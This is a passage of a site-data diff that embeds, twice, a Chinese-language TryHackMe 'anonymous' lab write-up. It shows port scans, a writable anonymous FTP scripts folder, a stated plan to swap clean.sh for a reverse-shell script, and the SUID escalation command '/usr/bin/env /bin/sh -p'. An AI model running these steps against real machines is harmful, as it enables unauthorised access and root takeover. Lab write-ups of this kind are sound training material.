href=\"#示例输出\">#\u003C/a>\u003C/h3>\n\u003Cp>如果一个文件具有 SUID 权限，你将看到类似以下的输出：\u003C/p>\n\u003Cp>\u003Ccode>-rwsr-xr-x 1 root root 12345 Apr 1 2024 /usr/bin/passwd\u003C/code>\u003C/p>\n\u003Cp>在这个例子中，\u003Ccode>/usr/bin/passwd\u003C/code> 是一个 SUID 程序，意味着即使普通用户执行它，它也会以 root 权限运行。\u003C/p>\n\u003Ch3 id=\"总结\">总结\u003Ca class=\"heading-anchor\" aria-label=\"定位到此小节\" href=\"#总结\">#\u003C/a>\u003C/h3>\n\u003Cp>通过使用 \u003Ccode>find\u003C/code> 命令查找具有 SUID 权限的程序，或者直接查看文件的权限，你可以识别出可能带来安全风险的程序。确保定期检查系统中具有 SUID 权限的程序，并限制它们的使用权限，尤其是对于不再需要的 SUID 程序。\u003C/p>\n\u003Ch2 id=\"总结-1\">总结\u003Ca class=\"heading-anchor\" aria-label=\"定位到此小节\" href=\"#总结-1\">#\u003C/a>\u003C/h2>",headings:[{id:"题目描述",text:"题目描述",depth:2},{id:"基本信息",text:"基本信息",depth:2},{id:"信息搜集",text:"信息搜集",depth:2},{id:"端口扫描",text:"端口扫描",depth:3},{id:"扫描总结",text:"扫描总结：",depth:3},{id:"路径枚举",text:"路径枚举",depth:3},{id:"漏洞发现",text:"漏洞发现",depth:2},{id:"漏洞利用",text:"漏洞利用",depth:2},{id:"webshell",text:"webshell",depth:2},{id:"usershell",text:"usershell",depth:2},{id:"rootshell",text:"rootshell",depth:2},{id:"知识点回顾",text:"知识点回顾",depth:2},{id:"使用find查找所有系统-suid-程序",text:"使用 find 查找所有系统 SUID 程序",depth:3},{id:"使用which或whereis确定程序的位置",text:"使用 which 或 whereis 确定程序的位置",depth:3},{id:"示例输出",text:"示例输出",depth:3},{id:"总结",text:"总结",depth:3},{id:"总结-1",text:"总结",depth:2}],newerPost:{title:"THM-wreath",url:"/posts/2024/wreath/"},olderPost:{title:"dogcat",url:"/posts/2024/dogcat/"}},uses:{params:["slug"]}}],
+							data: [null,{type:"data",data:{post:{id:"2024/anonymous",year:"2024",slug:"anonymous",segments:["2024","anonymous"],url:"/posts/2024/anonymous/",title:"anonymous",description:"尝试获取两个标志！扎根机器并证明您对基础知识的理解！这是一个面向初学者的虚拟机。获取这两个标志需要一些 Linux 和权限提升方法的基本知识。",author:"felix",pubDatetime:"2024-11-19T16:00:00.000Z",modDatetime:null,tags:["靶场","THM"],featured:false,draft:false,category:"lab",readingMinutes:3,wordCount:951,coverImage:"/assets/img/Pasted%20image%2020241120230510.png",canonicalURL:void 0},html:"\u003Ch2 id=\"题目描述\">\u003Ca class=\"heading-anchor\" aria-label=\"复制本节链接\" title=\"复制本节链接\" data-heading-marker=\"##\" href=\"#题目描述\">\u003Cspan data-glyph=\"marker\" aria-hidden=\"true\">##\u003C/span>\u003Cspan data-glyph=\"check\" aria-hidden=\"true\">✓\u003C/span>\u003C/a>题目描述\u003C/h2>\n\u003Cblockquote>\n\u003Cp>难度：middle\n描述：\n尝试获取两个标志！扎根机器并证明您对基础知识的理解！这是一个面向初学者的虚拟机。获取这两个标志需要一些 Linux 和权限提升方法的基本知识。\u003C/p>\n\u003C/blockquote>\n\u003Chr>\n\u003Ch2 id=\"基本信息\">\u003Ca class=\"heading-anchor\" aria-label=\"复制本节链接\" title=\"复制本节链接\" data-heading-marker=\"##\" href=\"#基本信息\">\u003Cspan data-glyph=\"marker\" aria-hidden=\"true\">##\u003C/span>\u003Cspan data-glyph=\"check\" aria-hidden=\"true\">✓\u003C/span>\u003C/a>基本信息\u003C/h2>\n\u003Cdiv class=\"table-scroll\">\u003Ctable class=\"article-table\">\n\u003Cthead>\n\u003Ctr>\n\u003Cth>🚀\u003C/th>\n\u003Cth>本地机器信息\u003C/th>\n\u003Cth>目标机器信息\u003C/th>\n\u003C/tr>\n\u003C/thead>\n\u003Ctbody>\n\u003Ctr>\n\u003Ctd>IP\u003C/td>\n\u003Ctd>10.17.5.121\u003C/td>\n\u003Ctd>10.10.226.88\u003C/td>\n\u003C/tr>\n\u003Ctr>\n\u003Ctd>OS\u003C/td>\n\u003Ctd>kali\u003C/td>\n\u003Ctd>linux\u003C/td>\n\u003C/tr>\n\u003C/tbody>\n\u003C/table>\u003C/div>\n\u003Ch2 id=\"信息搜集\">\u003Ca class=\"heading-anchor\" aria-label=\"复制本节链接\" title=\"复制本节链接\" data-heading-marker=\"##\" href=\"#信息搜集\">\u003Cspan data-glyph=\"marker\" aria-hidden=\"true\">##\u003C/span>\u003Cspan data-glyph=\"check\" aria-hidden=\"true\">✓\u003C/span>\u003C/a>信息搜集\u003C/h2>\n\u003Ch3 id=\"端口扫描\">\u003Ca class=\"heading-anchor\" aria-label=\"复制本节链接\" title=\"复制本节链接\" data-heading-marker=\"###\" href=\"#端口扫描\">\u003Cspan data-glyph=\"marker\" aria-hidden=\"true\">###\u003C/span>\u003Cspan data-glyph=\"check\" aria-hidden=\"true\">✓\u003C/span>\u003C/a>端口扫描\u003C/h3>\n\u003Cpre class=\"shiki shiki-themes github-light github-dark-dimmed\" style=\"--shiki-light:#24292e;--shiki-dark:#adbac7;--shiki-light-bg:#fff;--shiki-dark-bg:#22272e\" tabindex=\"0\">\u003Ccode class=\"language-text\">\u003Cspan class=\"line\">\u003Cspan>┌──(leo㉿HACK)-[~]\u003C/span>\u003C/span>\n\u003Cspan class=\"line\">\u003Cspan>└─$ naabu -host 10.10.226.88\u003C/span>\u003C/span>\n\u003Cspan class=\"line\">\u003Cspan>\u003C/span>\u003C/span>\n\u003Cspan class=\"line\">\u003Cspan>                  __\u003C/span>\u003C/span>\n\u003Cspan class=\"line\">\u003Cspan>  ___  ___  ___ _/ /  __ __\u003C/span>\u003C/span>\n\u003Cspan class=\"line\">\u003Cspan> / _ \\/ _ \\/ _ \\/ _ \\/ // /\u003C/span>\u003C/span>\n\u003Cspan class=\"line\">\u003Cspan>/_//_/\\_,_/\\_,_/_.__/\\_,_/\u003C/span>\u003C/span>\n\u003Cspan class=\"line\">\u003Cspan>\u003C/span>\u003C/span>\n\u003Cspan class=\"line\">\u003Cspan>                projectdiscovery.io\u003C/span>\u003C/span>\n\u003Cspan class=\"line\">\u003Cspan>\u003C/span>\u003C/span>\n\u003Cspan class=\"line\">\u003Cspan>[INF] Current naabu version 2.3.1 (outdated)\u003C/span>\u003C/span>\n\u003Cspan class=\"line\">\u003Cspan>[INF] Running CONNECT scan with non root privileges\u003C/span>\u003C/span>\n\u003Cspan class=\"line\">\u003Cspan>10.10.226.88:445\u003C/span>\u003C/span>\n\u003Cspan class=\"line\">\u003Cspan>10.10.226.88:21\u003C/span>\u003C/span>\n\u003Cspan class=\"line\">\u003Cspan>10.10.226.88:139\u003C/span>\u003C/span>\n\u003Cspan class=\"line\">\u003Cspan>10.10.226.88:22\u003C/span>\u003C/span>\n\u003Cspan class=\"line\">\u003Cspan>[INF] Found 4 ports on host 10.10.226.88 (10.10.226.88)\u003C/span>\u003C/span>\n\u003Cspan class=\"line\">\u003Cspan>\u003C/span>\u003C/span>\u003C/code>\u003C/pre>\n\u003Cp>指纹扫描\u003C/p>\n\u003Cpre class=\"shiki shiki-themes github-light github-dark-dimmed\" style=\"--shiki-light:#24292e;--shiki-dark:#adbac7;--shiki-light-bg:#fff;--shiki-dark-bg:#22272e\" tabindex=\"0\">\u003Ccode class=\"language-text\">\u003Cspan class=\"line\">\u003Cspan>nmap -sCV -p 21,22,139,445 10.10.226.88 --min-rate 10000\u003C/span>\u003C/span>\n\u003Cspan class=\"line\">\u003Cspan>\u003C/span>\u003C/span>\n\u003Cspan class=\"line\">\u003Cspan>PORT    STATE SERVICE     VERSION\u003C/span>\u003C/span>\n\u003Cspan class=\"line\">\u003Cspan>21/tcp  open  ftp         vsftpd 2.0.8 or later\u003C/span>\u003C/span>\n\u003Cspan class=\"line\">\u003Cspan>| ftp-anon: Anonymous FTP login allowed (FTP code 230)\u003C/span>\u003C/span>\n\u003Cspan class=\"line\">\u003Cspan>|_drwxrwxrwx    2 111      113          4096 Jun 04  2020 scripts [NSE: writeable]\u003C/span>\u003C/span>\n\u003Cspan class=\"line\">\u003Cspan>| ftp-syst:\u003C/span>\u003C/span>\n\u003Cspan class=\"line\">\u003Cspan>|   STAT:\u003C/span>\u003C/span>\n\u003Cspan class=\"line\">\u003Cspan>| FTP server status:\u003C/span>\u003C/span>\n\u003Cspan class=\"line\">\u003Cspan>|      Connected to ::ffff:10.17.5.121\u003C/span>\u003C/span>\n\u003Cspan class=\"line\">\u003Cspan>|      Logged in as ftp\u003C/span>\u003C/span>\n\u003Cspan class=\"line\">\u003Cspan>|      TYPE: ASCII\u003C/span>\u003C/span>\n\u003Cspan class=\"line\">\u003Cspan>|      No session bandwidth limit\u003C/span>\u003C/span>\n\u003Cspan class=\"line\">\u003Cspan>|      Session timeout in seconds is 300\u003C/span>\u003C/span>\n\u003Cspan class=\"line\">\u003Cspan>|      Control connection is plain text\u003C/span>\u003C/span>\n\u003Cspan class=\"line\">\u003Cspan>|      Data connections will be plain text\u003C/span>\u003C/span>\n\u003Cspan class=\"line\">\u003Cspan>|      At session startup, client count was 3\u003C/span>\u003C/span>\n\u003Cspan class=\"line\">\u003Cspan>|      vsFTPd 3.0.3 - secure, fast, stable\u003C/span>\u003C/span>\n\u003Cspan class=\"line\">\u003Cspan>|_End of status\u003C/span>\u003C/span>\n\u003Cspan class=\"line\">\u003Cspan>22/tcp  open  ssh         OpenSSH 7.6p1 Ubuntu 4ubuntu0.3 (Ubuntu Linux; protocol 2.0)\u003C/span>\u003C/span>\n\u003Cspan class=\"line\">\u003Cspan>| ssh-hostkey:\u003C/span>\u003C/span>\n\u003Cspan class=\"line\">\u003Cspan>|   2048 8b:ca:21:62:1c:2b:23:fa:6b:c6:1f:a8:13:fe:1c:68 (RSA)\u003C/span>\u003C/span>\n\u003Cspan class=\"line\">\u003Cspan>|   256 95:89:a4:12:e2:e6:ab:90:5d:45:19:ff:41:5f:74:ce (ECDSA)\u003C/span>\u003C/span>\n\u003Cspan class=\"line\">\u003Cspan>|_  256 e1:2a:96:a4:ea:8f:68:8f:cc:74:b8:f0:28:72:70:cd (ED25519)\u003C/span>\u003C/span>\n\u003Cspan class=\"line\">\u003Cspan>139/tcp open  netbios-ssn Samba smbd 3.X - 4.X (workgroup: WORKGROUP)\u003C/span>\u003C/span>\n\u003Cspan class=\"line\">\u003Cspan>445/tcp open  netbios-ssn Samba smbd 4.7.6-Ubuntu (workgroup: WORKGROUP)\u003C/span>\u003C/span>\n\u003Cspan class=\"line\">\u003Cspan>Service Info: Host: ANONYMOUS; OS: Linux; CPE: cpe:/o:linux:linux_kernel\u003C/span>\u003C/span>\n\u003Cspan class=\"line\">\u003Cspan>\u003C/span>\u003C/span>\n\u003Cspan class=\"line\">\u003Cspan>Host script results:\u003C/span>\u003C/span>\n\u003Cspan class=\"line\">\u003Cspan>|_nbstat: NetBIOS name: ANONYMOUS, NetBIOS user: &#x3C;unknown>, NetBIOS MAC: &#x3C;unknown> (unknown)\u003C/span>\u003C/span>\n\u003Cspan class=\"line\">\u003Cspan>| smb-os-discovery:\u003C/span>\u003C/span>\n\u003Cspan class=\"line\">\u003Cspan>|   OS: Windows 6.1 (Samba 4.7.6-Ubuntu)\u003C/span>\u003C/span>\n\u003Cspan class=\"line\">\u003Cspan>|   Computer name: anonymous\u003C/span>\u003C/span>\n\u003Cspan class=\"line\">\u003Cspan>|   NetBIOS computer name: ANONYMOUS\\x00\u003C/span>\u003C/span>\n\u003Cspan class=\"line\">\u003Cspan>|   Domain name: \\x00\u003C/span>\u003C/span>\n\u003Cspan class=\"line\">\u003Cspan>|   FQDN: anonymous\u003C/span>\u003C/span>\n\u003Cspan class=\"line\">\u003Cspan>|_  System time: 2024-11-20T14:30:58+00:00\u003C/span>\u003C/span>\n\u003Cspan class=\"line\">\u003Cspan>| smb-security-mode:\u003C/span>\u003C/span>\n\u003Cspan class=\"line\">\u003Cspan>|   account_used: guest\u003C/span>\u003C/span>\n\u003Cspan class=\"line\">\u003Cspan>|   authentication_level: user\u003C/span>\u003C/span>\n\u003Cspan class=\"line\">\u003Cspan>|   challenge_response: supported\u003C/span>\u003C/span>\n\u003Cspan class=\"line\">\u003Cspan>|_  message_signing: disabled (dangerous, but default)\u003C/span>\u003C/span>\n\u003Cspan class=\"line\">\u003Cspan>| smb2-security-mode:\u003C/span>\u003C/span>\n\u003Cspan class=\"line\">\u003Cspan>|   2.02:\u003C/span>\u003C/span>\n\u003Cspan class=\"line\">\u003Cspan>|_    Message signing enabled but not required\u003C/span>\u003C/span>\n\u003Cspan class=\"line\">\u003Cspan>| smb2-time:\u003C/span>\u003C/span>\n\u003Cspan class=\"line\">\u003Cspan>|   date: 2024-11-20T14:30:58\u003C/span>\u003C/span>\n\u003Cspan class=\"line\">\u003Cspan>|_  start_date: N/A\u003C/span>\u003C/span>\n\u003Cspan class=\"line\">\u003Cspan>\u003C/span>\u003C/span>\n\u003Cspan class=\"line\">\u003Cspan>Service detection performed. Please report any incorrect results at https://nmap.org/submit/ .\u003C/span>\u003C/span>\n\u003Cspan class=\"line\">\u003Cspan>Nmap done: 1 IP address (1 host up) scanned in 22.17 seconds\u003C/span>\u003C/span>\u003C/code>\u003C/pre>\n\u003Ch3 id=\"扫描总结\">\u003Ca class=\"heading-anchor\" aria-label=\"复制本节链接\" title=\"复制本节链接\" data-heading-marker=\"###\" href=\"#扫描总结\">\u003Cspan data-glyph=\"marker\" aria-hidden=\"true\">###\u003C/span>\u003Cspan data-glyph=\"check\" aria-hidden=\"true\">✓\u003C/span>\u003C/a>扫描总结：\u003C/h3>\n\u003Col>\n\u003Cli>\u003Cstrong>目标主机\u003C/strong>：\n\u003Cul>\n\u003Cli>IP 地址：\u003Ccode>10.10.226.88\u003C/code>\u003C/li>\n\u003Cli>主机状态：在线，延迟 0.27s\u003C/li>\n\u003Cli>操作系统：Linux，使用 Samba 服务模拟 Windows 信息（版本 Samba 4.7.6）\u003C/li>\n\u003C/ul>\n\u003C/li>\n\u003C/ol>\n\u003Chr>\n\u003Col start=\"2\">\n\u003Cli>\u003Cstrong>端口信息\u003C/strong>：\n\u003Cul>\n\u003Cli>\n\u003Cp>\u003Cstrong>21/tcp (FTP)\u003C/strong>：\u003C/p>\n\u003Cul>\n\u003Cli>服务：vsftpd 3.0.3\u003C/li>\n\u003Cli>特性：\n\u003Cul>\n\u003Cli>支持匿名登录（Anonymous FTP）\u003C/li>\n\u003Cli>存在一个可写目录：\u003Ccode>/scripts\u003C/code>\u003C/li>\n\u003Cli>没有会话带宽限制\u003C/li>\n\u003C/ul>\n\u003C/li>\n\u003Cli>安全性：匿名登录与可写目录可能存在敏感信息或恶意文件上传的风险。\u003C/li>\n\u003C/ul>\n\u003C/li>\n\u003Cli>\n\u003Cp>\u003Cstrong>22/tcp (SSH)\u003C/strong>：\u003C/p>\n\u003Cul>\n\u003Cli>服务：OpenSSH 7.6p1 (Ubuntu)\u003C/li>\n\u003Cli>支持协议：SSH 2.0\u003C/li>\n\u003Cli>Hostkey 类型：RSA、ECDSA、ED25519\u003C/li>\n\u003Cli>安全性：未显示明显漏洞，但可尝试弱口令或暴力破解测试。\u003C/li>\n\u003C/ul>\n\u003C/li>\n\u003Cli>\n\u003Cp>\u003Cstrong>139/tcp 和 445/tcp (SMB)\u003C/strong>：\u003C/p>\n\u003Cul>\n\u003Cli>服务：Samba 文件共享服务\u003C/li>\n\u003Cli>版本：Samba 4.7.6-Ubuntu\u003C/li>\n\u003Cli>特性：\n\u003Cul>\n\u003Cli>NetBIOS 名称：\u003Ccode>ANONYMOUS\u003C/code>\u003C/li>\n\u003Cli>工作组：\u003Ccode>WORKGROUP\u003C/code>\u003C/li>\n\u003Cli>认证模式：用户级别认证，但消息签名被禁用（不安全）\u003C/li>\n\u003Cli>系统时间：\u003Ccode>2024-11-20T14:30:58\u003C/code>\u003C/li>\n\u003C/ul>\n\u003C/li>\n\u003C/ul>\n\u003C/li>\n\u003C/ul>\n\u003C/li>\n\u003C/ol>\n\u003Chr>\n\u003Col start=\"3\">\n\u003Cli>\u003Cstrong>潜在风险\u003C/strong>：\n\u003Cul>\n\u003Cli>FTP 匿名登录和可写目录可能被用于上传恶意文件。\u003C/li>\n\u003Cli>SMB 消息签名被禁用，可能受到中间人攻击。\u003C/li>\n\u003Cli>可以进一步枚举 SMB 服务，查看是否存在敏感共享目录。\u003C/li>\n\u003Cli>端口 22 可以尝试基于暴力破解或默认凭据的测试。\u003C/li>\n\u003C/ul>\n\u003C/li>\n\u003C/ol>\n\u003Chr>\n\u003Cp>\u003Cstrong>下一步建议\u003C/strong>：\u003C/p>\n\u003Col>\n\u003Cli>\n\u003Cp>\u003Cstrong>针对 FTP\u003C/strong>：\u003C/p>\n\u003Cul>\n\u003Cli>登录匿名 FTP，检查可用文件或上传测试文件验证是否支持写入。\u003C/li>\n\u003Cli>检查 \u003Ccode>/scripts\u003C/code> 目录下是否存在敏感文件。\u003C/li>\n\u003C/ul>\n\u003C/li>\n\u003Cli>\n\u003Cp>\u003Cstrong>针对 SMB\u003C/strong>：\u003C/p>\n\u003Cul>\n\u003Cli>使用 \u003Ccode>smbclient\u003C/code> 或其他工具进一步枚举共享资源。\u003C/li>\n\u003Cli>确认是否有未授权访问的目录或敏感数据。\u003C/li>\n\u003C/ul>\n\u003C/li>\n\u003Cli>\n\u003Cp>\u003Cstrong>针对 SSH\u003C/strong>：\u003C/p>\n\u003Cul>\n\u003Cli>尝试弱口令暴力破解或利用已知漏洞进行测试。\u003C/li>\n\u003C/ul>\n\u003C/li>\n\u003Cli>\n\u003Cp>\u003Cstrong>综合测试\u003C/strong>：\u003C/p>\n\u003Cul>\n\u003Cli>针对 SMB 和 FTP 的未授权访问，重点检查是否泄露敏感信息或配置文件。\u003C/li>\n\u003C/ul>\n\u003C/li>\n\u003C/ol>\n\u003Cpre class=\"shiki shiki-themes github-light github-dark-dimmed\" style=\"--shiki-light:#24292e;--shiki-dark:#adbac7;--shiki-light-bg:#fff;--shiki-dark-bg:#22272e\" tabindex=\"0\">\u003Ccode class=\"language-text\">\u003Cspan class=\"line\">\u003Cspan>┌──(leo㉿HACK)-[~]\u003C/span>\u003C/span>\n\u003Cspan class=\"line\">\u003Cspan>└─$ cat clean.sh\u003C/span>\u003C/span>\n\u003Cspan class=\"line\">\u003Cspan>#!/bin/bash\u003C/span>\u003C/span>\n\u003Cspan class=\"line\">\u003Cspan>\u003C/span>\u003C/span>\n\u003Cspan class=\"line\">\u003Cspan>tmp_files=0\u003C/span>\u003C/span>\n\u003Cspan class=\"line\">\u003Cspan>echo $tmp_files\u003C/span>\u003C/span>\n\u003Cspan class=\"line\">\u003Cspan>if [ $tmp_files=0 ]\u003C/span>\u003C/span>\n\u003Cspan class=\"line\">\u003Cspan>then\u003C/span>\u003C/span>\n\u003Cspan class=\"line\">\u003Cspan>        echo \"Running cleanup script:  nothing to delete\" >> /var/ftp/scripts/removed_files.log\u003C/span>\u003C/span>\n\u003Cspan class=\"line\">\u003Cspan>else\u003C/span>\u003C/span>\n\u003Cspan class=\"line\">\u003Cspan>    for LINE in $tmp_files; do\u003C/span>\u003C/span>\n\u003Cspan class=\"line\">\u003Cspan>        rm -rf /tmp/$LINE &#x26;&#x26; echo \"$(date) | Removed file /tmp/$LINE\" >> /var/ftp/scripts/removed_files.log;done\u003C/span>\u003C/span>\n\u003Cspan class=\"line\">\u003Cspan>fi\u003C/span>\u003C/span>\u003C/code>\u003C/pre>\n\u003Cp>思路：\n上传恶意的clean.sh 替换这个 导致反弹shell\u003C/p>\n\u003Ch3 id=\"路径枚举\">\u003Ca class=\"heading-anchor\" aria-label=\"复制本节链接\" title=\"复制本节链接\" data-heading-marker=\"###\" href=\"#路径枚举\">\u003Cspan data-glyph=\"marker\" aria-hidden=\"true\">###\u003C/span>\u003Cspan data-glyph=\"check\" aria-hidden=\"true\">✓\u003C/span>\u003C/a>路径枚举\u003C/h3>\n\u003Ch2 id=\"漏洞发现\">\u003Ca class=\"heading-anchor\" aria-label=\"复制本节链接\" title=\"复制本节链接\" data-heading-marker=\"##\" href=\"#漏洞发现\">\u003Cspan data-glyph=\"marker\" aria-hidden=\"true\">##\u003C/span>\u003Cspan data-glyph=\"check\" aria-hidden=\"true\">✓\u003C/span>\u003C/a>漏洞发现\u003C/h2>\n\u003Ch2 id=\"漏洞利用\">\u003Ca class=\"heading-anchor\" aria-label=\"复制本节链接\" title=\"复制本节链接\" data-heading-marker=\"##\" href=\"#漏洞利用\">\u003Cspan data-glyph=\"marker\" aria-hidden=\"true\">##\u003C/span>\u003Cspan data-glyph=\"check\" aria-hidden=\"true\">✓\u003C/span>\u003C/a>漏洞利用\u003C/h2>\n\u003Ch2 id=\"webshell\">\u003Ca class=\"heading-anchor\" aria-label=\"复制本节链接\" title=\"复制本节链接\" data-heading-marker=\"##\" href=\"#webshell\">\u003Cspan data-glyph=\"marker\" aria-hidden=\"true\">##\u003C/span>\u003Cspan data-glyph=\"check\" aria-hidden=\"true\">✓\u003C/span>\u003C/a>webshell\u003C/h2>\n\u003Ch2 id=\"usershell\">\u003Ca class=\"heading-anchor\" aria-label=\"复制本节链接\" title=\"复制本节链接\" data-heading-marker=\"##\" href=\"#usershell\">\u003Cspan data-glyph=\"marker\" aria-hidden=\"true\">##\u003C/span>\u003Cspan data-glyph=\"check\" aria-hidden=\"true\">✓\u003C/span>\u003C/a>usershell\u003C/h2>\n\u003Cp>\u003Cimg src=\"/assets/img/Pasted%20image%2020241120230510.png\" alt=\"\" loading=\"lazy\" decoding=\"async\">\u003C/p>\n\u003Ch2 id=\"rootshell\">\u003Ca class=\"heading-anchor\" aria-label=\"复制本节链接\" title=\"复制本节链接\" data-heading-marker=\"##\" href=\"#rootshell\">\u003Cspan data-glyph=\"marker\" aria-hidden=\"true\">##\u003C/span>\u003Cspan data-glyph=\"check\" aria-hidden=\"true\">✓\u003C/span>\u003C/a>rootshell\u003C/h2>\n\u003Cp>env具有suid 权限可以进行提权\u003C/p>\n\u003Cpre class=\"shiki shiki-themes github-light github-dark-dimmed\" style=\"--shiki-light:#24292e;--shiki-dark:#adbac7;--shiki-light-bg:#fff;--shiki-dark-bg:#22272e\" tabindex=\"0\">\u003Ccode class=\"language-text\">\u003Cspan class=\"line\">\u003Cspan>/usr/bin/env /bin/sh -p\u003C/span>\u003C/span>\u003C/code>\u003C/pre>\n\u003Ch2 id=\"知识点回顾\">\u003Ca class=\"heading-anchor\" aria-label=\"复制本节链接\" title=\"复制本节链接\" data-heading-marker=\"##\" href=\"#知识点回顾\">\u003Cspan data-glyph=\"marker\" aria-hidden=\"true\">##\u003C/span>\u003Cspan data-glyph=\"check\" aria-hidden=\"true\">✓\u003C/span>\u003C/a>知识点回顾\u003C/h2>\n\u003Ch3 id=\"使用find查找所有系统-suid-程序\">\u003Ca class=\"heading-anchor\" aria-label=\"复制本节链接\" title=\"复制本节链接\" data-heading-marker=\"###\" href=\"#使用find查找所有系统-suid-程序\">\u003Cspan data-glyph=\"marker\" aria-hidden=\"true\">###\u003C/span>\u003Cspan data-glyph=\"check\" aria-hidden=\"true\">✓\u003C/span>\u003C/a>使用 \u003Ccode>find\u003C/code> 查找所有系统 SUID 程序\u003C/h3>\n\u003Cp>可以更精确地查看系统中常见的目录中具有 SUID 权限的程序，例如：\u003C/p>\n\u003Cp>\u003Ccode>find /bin /sbin /usr/bin /usr/sbin -type f -perm -4000 2>/dev/null\u003C/code>\u003C/p>\n\u003Cp>这些目录通常包含系统的可执行文件，通过此命令你可以检查这些目录中是否存在具有 SUID 权限的文件。\u003C/p>\n\u003Ch3 id=\"使用which或whereis确定程序的位置\">\u003Ca class=\"heading-anchor\" aria-label=\"复制本节链接\" title=\"复制本节链接\" data-heading-marker=\"###\" href=\"#使用which或whereis确定程序的位置\">\u003Cspan data-glyph=\"marker\" aria-hidden=\"true\">###\u003C/span>\u003Cspan data-glyph=\"check\" aria-hidden=\"true\">✓\u003C/span>\u003C/a>使用 \u003Ccode>which\u003C/code> 或 \u003Ccode>whereis\u003C/code> 确定程序的位置\u003C/h3>\n\u003Cp>如果你怀疑某个程序具有 SUID 权限，可以使用 \u003Ccode>which\u003C/code> 或 \u003Ccode>whereis\u003C/code> 命令来查找该程序的路径，然后使用 \u003Ccode>ls -l\u003C/code> 查看其权限：\u003C/p>\n\u003Cp>\u003Ccode>which &#x3C;program_name>\u003C/code>\u003C/p>\n\u003Cp>\u003Ccode>which passwd\u003C/code>\u003C/p>\n\u003Cp>然后查看 \u003Ccode>passwd\u003C/code> 程序的权限：\u003C/p>\n\u003Cp>\u003Ccode>ls -l $(which passwd)\u003C/code>\u003C/p>\n\u003Ch3 id=\"示例输出\">\u003Ca class=\"heading-anchor\" aria-label=\"复制本节链接\" title=\"复制本节链接\" data-heading-marker=\"###\" href=\"#示例输出\">\u003Cspan data-glyph=\"marker\" aria-hidden=\"true\">###\u003C/span>\u003Cspan data-glyph=\"check\" aria-hidden=\"true\">✓\u003C/span>\u003C/a>示例输出\u003C/h3>\n\u003Cp>如果一个文件具有 SUID 权限，你将看到类似以下的输出：\u003C/p>\n\u003Cp>\u003Ccode>-rwsr-xr-x 1 root root 12345 Apr 1 2024 /usr/bin/passwd\u003C/code>\u003C/p>\n\u003Cp>在这个例子中，\u003Ccode>/usr/bin/passwd\u003C/code> 是一个 SUID 程序，意味着即使普通用户执行它，它也会以 root 权限运行。\u003C/p>\n\u003Ch3 id=\"总结\">\u003Ca class=\"heading-anchor\" aria-label=\"复制本节链接\" title=\"复制本节链接\" data-heading-marker=\"###\" href=\"#总结\">\u003Cspan data-glyph=\"marker\" aria-hidden=\"true\">###\u003C/span>\u003Cspan data-glyph=\"check\" aria-hidden=\"true\">✓\u003C/span>\u003C/a>总结\u003C/h3>\n\u003Cp>通过使用 \u003Ccode>find\u003C/code> 命令查找具有 SUID 权限的程序，或者直接查看文件的权限，你可以识别出可能带来安全风险的程序。确保定期检查系统中具有 SUID 权限的程序，并限制它们的使用权限，尤其是对于不再需要的 SUID 程序。\u003C/p>\n\u003Ch2 id=\"总结-1\">\u003Ca class=\"heading-anchor\" aria-label=\"复制本节链接\" title=\"复制本节链接\" data-heading-marker=\"##\" href=\"#总结-1\">\u003Cspan data-glyph=\"marker\" aria-hidden=\"true\">##\u003C/span>\u003Cspan data-glyph=\"check\" aria-hidden=\"true\">✓\u003C/span>\u003C/a>总结\u003C/h2>",headings:[{id:"题目描述",text:"题目描述",depth:2},{id:"基本信息",text:"基本信息",depth:2},{id:"信息搜集",text:"信息搜集",depth:2},{id:"端口扫描",text:"端口扫描",depth:3},{id:"扫描总结",text:"扫描总结：",depth:3},{id:"路径枚举",text:"路径枚举",depth:3},{id:"漏洞发现",text:"漏洞发现",depth:2},{id:"漏洞利用",text:"漏洞利用",depth:2},{id:"webshell",text:"webshell",depth:2},{id:"usershell",text:"usershell",depth:2},{id:"rootshell",text:"rootshell",depth:2},{id:"知识点回顾",text:"知识点回顾",depth:2},{id:"使用find查找所有系统-suid-程序",text:"使用 find 查找所有系统 SUID 程序",depth:3},{id:"使用which或whereis确定程序的位置",text:"使用 which 或 whereis 确定程序的位置",depth:3},{id:"示例输出",text:"示例输出",depth:3},{id:"总结",text:"总结",depth:3},{id:"总结-1",text:"总结",depth:2}],newerPost:{title:"THM-wreath",url:"/posts/2024/wreath/"},olderPost:{title:"dogcat",url:"/posts/2024/dogcat/"}},uses:{params:["slug"]}}],
 							form: null,
 							error: null
 						});
